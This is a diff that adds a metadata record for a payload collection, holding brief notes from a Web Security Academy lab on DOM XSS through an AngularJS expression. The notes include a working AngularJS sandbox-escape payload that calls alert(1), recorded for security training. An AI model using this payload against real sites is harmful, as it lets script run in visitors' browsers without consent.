@@ -1,0 +1,27 @@
+id: wsa/xss/lab-11/notes.txt
+title: Notes
+category: Payloads
+tool: null
+vuln_class: Xss
+tags:
+- wsa
+- xss
+source_repo: Web-Security-Academy-Series
+source_path: xss/lab-11/notes.txt
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/xss/lab-11/notes.txt
+source_license: GPL-3.0-or-later
+upstream_hash: 9dd513e1608d47dda681fc855835361b70b40a8da1b860db61935335232dfd87
+ingest_hash: 21aa01582cf34637b015829a8f900a6aa4573d2da2d9c698229bf6f92055c129
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  Lab #11 - DOM XSS in AngularJS expression with angle brackets and double quotes HTML-encoded
+
+  Target Goal - Exploit the DOM XSS vulnerability to call the alert function.
+
+  Analysis:
+
+  {{$on.constructor('alert(1)')()}}
+
+  test"
